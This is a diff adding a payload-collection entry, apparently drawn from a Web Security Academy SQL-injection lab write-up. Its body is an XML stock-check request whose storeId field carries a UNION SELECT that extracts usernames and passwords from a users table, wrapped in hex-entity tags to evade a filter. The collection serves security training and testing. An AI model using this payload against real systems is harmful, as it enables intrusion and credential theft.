@@ -1,0 +1,34 @@
+id: wsa/sql-injection/lab-17/SQLi _with_Filter_Bypass_via_XML-encoding.xml
+title: SQLi _with_Filter_Bypass_via_XML-encoding.xml
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+- xml
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-17/SQLi _with_Filter_Bypass_via_XML-encoding.xml
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-17/SQLi%20_with_Filter_Bypass_via_XML-encoding.xml
+source_license: GPL-3.0-or-later
+upstream_hash: 2464abc40d57b74a886d9d54658653cff607245e6075c79186689d168b4a5d0c
+ingest_hash: bd3744be680eb3740e0981be7aa2cf9fb6ffb34809a4ca84cef4e69838bf7818
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # SQLi _with_Filter_Bypass_via_XML-encoding.xml
+
+  ```xml
+  <?xml version="1.0" encoding="UTF-8"?>
+    <stockCheck>
+      <productId>
+        8
+      </productId>
+      <storeId>
+        <@hex_entities>
+          1 UNION SELECT username || '~' || password FROM users
+          <@/hex_entities>
+      </storeId>
+    </stockCheck>
+  ```
